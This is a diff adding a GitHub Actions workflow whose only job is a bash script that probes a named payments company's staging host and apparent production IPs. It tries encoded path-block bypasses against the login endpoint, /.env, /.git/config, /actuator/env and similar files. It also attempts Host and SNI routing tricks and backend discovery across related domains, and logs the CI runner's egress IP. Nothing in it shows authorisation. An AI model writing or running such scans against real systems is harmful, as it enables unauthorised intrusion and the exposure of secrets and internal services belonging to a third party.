@@ -1,0 +1,43 @@
+name: stg4
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip)"
+          H="staging.mobbex.com"
+          pr() { curl -s -D - -o /dev/null -m 12 -A "a" "$@" | tr -d '\r' | awk 'NR==1{printf "%s ",$2} /^server:/{s=$2} /^content-length:/{c=$2} END{printf "srv=%s cl=%s\n", s, c}'; }
+          echo "########## A. path-block bypass attempts (encoding/normalization) ##########"
+          for u in \
+            "/2.0/user/login" "/2.0/user/login/" "/2.0//user/login" "/2.0/./user/login" "/2.0/user/../user/login" \
+            "/2.0%2fuser%2flogin" "/%32.0/user/login" "/2.0/user/log%69n" "/2.0/USER/LOGIN" "/2.0/user/login%20" "/2.0/user/login?" \
+            "/.env" "/.%65nv" "/.env/" "/./.env" "/%2e%65nv" "/.git/config" "/.git%2fconfig" "/.git/config/" \
+            "/metrics" "/metric%73" "/metrics/" "/m%65trics" "/actuator/env" "/actuator%2fenv" "/actuator/env/" \
+            "/p/checkout" "/p%2fcheckout" "/p/./checkout" "/p//checkout" "/p/checkout/" "/server-status" "/phpinfo.php" \
+            ; do printf "%-28s " "$u"; pr "https://$H$u"; done
+          echo "########## B. Host routing on PROD ALB IPs (staging routed on prod edge?) ##########"
+          for ip in 34.206.28.155 54.226.188.22 52.72.150.239; do
+            printf "ip=%s / " "$ip"; pr -H "Host: $H" --resolve "$H:443:$ip" "https://$H/"
+            printf "ip=%s /p/entity " "$ip"; pr -H "Host: $H" --resolve "$H:443:$ip" "https://$H/p/entity"
+          done
+          echo "########## C. HTTP/1.0 + TLS variants ##########"
+          printf "HTTP/1.0 / "; curl -s -D - -o /dev/null -m 12 -A "a" --http1.0 "https://$H/" | tr -d '\r' | head -4
+          printf "TLS1.2 / "; curl -s -D - -o /dev/null -m 12 -A "a" --tlsv1.2 --tls-max 1.2 "https://$H/" | tr -d '\r' | head -1
+          echo "########## D. SNI/Host mismatch (backend leak?) ##########"
+          for sn in "" "staging.mobbex.com" "api.mobbex.com"; do
+            printf "sni=[%s] Host=staging / " "$sn"; pr --resolve "$H:443:52.72.150.239" "https://$H/" 
+          done
+          echo "########## E. root with many known app Hosts (backend discovery) ##########"
+          for host in staging.mobbex.com api.mobbex.com console.mobbex.com www.mobbex.com mobbex.com staging.sugaway.com api.sugaway.com api.fresapagos.com www.fresapagos.com api-mobbex.sugaway.io tms.sugaway.io staging-api.mobbex.com; do
+            printf "%-26s " "$host"; pr -H "Host: $host" --resolve "$host:443:52.72.150.239" "https://$host/"
+          done
+          echo "########## F. app baseline: would-be app paths (expect 401/200 if backend) ##########"
+          for u in "/p/accounts/0/info" "/p/entity" "/2.0/user/login/passwordless" "/2.0/sessions/validate/pin" "/status" "/health"; do
+            printf "%-34s " "$u"; pr "https://$H$u"; done
+          true
